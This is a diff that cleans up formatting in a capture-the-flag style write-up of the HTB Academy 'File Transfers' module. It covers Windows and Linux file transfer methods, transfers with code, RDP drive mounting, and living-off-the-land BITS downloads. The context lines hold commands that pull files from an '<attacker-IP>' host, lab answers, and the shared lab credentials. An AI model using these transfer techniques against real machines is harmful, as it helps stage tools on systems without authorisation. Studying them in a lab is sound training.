@@ -67,7 +67,6 @@ Throughout the module, those steps will be referred as 'login to the
 Linux/Windows target machine'.
 
 
-
 ### Windows File Transfer Methods
 
 > **Lab Question (Page 2)**: Download the file flag.txt from the web root using wget from the Pwnbox. Submit the contents of the file as your answer.
@@ -124,9 +123,6 @@ the section: 'htb-student:HTB_@cademy_stdnt!'
 *_Figure 3.2 — Lab execution and output verification (Page 3)_*
 
 
-
-### To set the server in the pwnbox, we will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -143,7 +139,6 @@ iwr -uri http://<attakcer-IP>:8080/upload_win.zip -outfile
 upload_win.zip
 
 
-
 Here is the file!
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/file-transfers/p004_01.jpg)
@@ -158,9 +153,6 @@ Here is the file!
 ![Figure 4.4 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/file-transfers/p004_04.png)
 *_Figure 4.4 — Lab execution and output verification (Page 4)_*
 
-
-
-### Lets extract it
 
 > **Lab Question (Page 5)**: Connect to the target machine via RDP and practice various file transfer operations (upload and download) with your attack host. Type "DONE" when finished.
 >
@@ -197,15 +189,11 @@ sudo pip3 install pyftpdlib
 *_Figure 5.3 — Lab execution and output verification (Page 5)_*
 
 
-
-### powershell command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
 sudo python3 -m pyftpdlib --port 21
 ```
-
 
 
 On the target machine, we will download the file to C:\Users\Public, using the
@@ -215,8 +203,6 @@ powershell command:
 ```
 Net.WebClient).DownloadFile('ftp://10.10.14.116/upload_win.z
 ip', 'C:\Users\Public\upload_win.zip')
-
-
 
 
 And here is the downloaded file.
@@ -232,7 +218,6 @@ And here is the downloaded file.
 
 ![Figure 6.4 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/file-transfers/p006_04.jpg)
 *_Figure 6.4 — Lab execution and output verification (Page 6)_*
-
 
 
 ### Linux File Transfer Methods
@@ -286,14 +271,12 @@ python -m http.server 8080
 ```
 
 
-
 While the server is running, lets ssh login to the target machine with the
 provided credentials 'htb-student:HTB_@cademy_stdnt!'.
 When inside, we will download the the file with 'wget':
 ```bash
 wget http://<attacker-IP>:8080/upload_nix.txt
 ```
-
 
 
 Lets run the hasher on the txt file:
@@ -311,9 +294,6 @@ hasher upload_nix.txt
 *_Figure 8.3 — Lab execution and output verification (Page 8)_*
 
 
-
-### pwnbox)
-
 > **Lab Question (Page 9)**: Connect to the target machine via SSH and practice various file transfer operations (upload and download) with your attack host (workstation). Type "DONE" when finished.
 >
 > **Flag / Answer**: `DONE`
@@ -328,7 +308,6 @@ curl http://<target-IP>/flag.txt > flag.txt
 ```
 
 
-
 For upload via ssh: we can use scp (on the pwnbox):
 ```bash
 scp upload_nix.txt htb-student@<target-IP>:/home/htb-student
@@ -340,7 +319,6 @@ to upload 'upload_nix' to the target machine, to path '/home/htb-student'
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/file-transfers/p009_02.jpg)
 *_Figure 9.2 — Lab execution and output verification (Page 9)_*
-
 
 
 ### Transferring Files with Code
@@ -382,7 +360,6 @@ Net::HTTP.get(URI.parse("http://`<target-IP>`:8080/flag.txt")))'
 *_Figure 10.2 — Lab execution and output verification (Page 10)_*
 
 
-
 ### Miscellaneous File Transfer Methods
 
 > **Lab Question (Page 11)**: Use xfreerdp or rdesktop to connect to the target machine via RDP (Username: htb-student | Password:HTB_@cademy_stdnt!) and mount a Linux directory to practice file transfer operations (upload and download) with your attack host. Type "DONE" when finished.
@@ -416,7 +393,6 @@ The flag is sucsessfully mounted on the windows machine.
 *_Figure 11.2 — Lab execution and output verification (Page 11)_*
 
 
-
 ### Living off The Land
 
 > **Lab Question (Page 12)**: Connect to the target machine via RDP ((Username: htb- student | Password:HTB_@cademy_stdnt!)) and use Living Off The Land techniques presented in this section or any other found on the LOLBAS and GTFOBins websites to transfer files between the Pwnbox and the Windows target. Type "DONE" when finished.
@@ -440,7 +416,6 @@ student\Documents', and run the command:
 Import-Module bitstransfer; Start-BitsTransfer -Source
 "http://`<attacker-IP>`/flag.txt" -Destination ".\flag.txt"
 ```
-
 
 
 And we have the flag transferred.
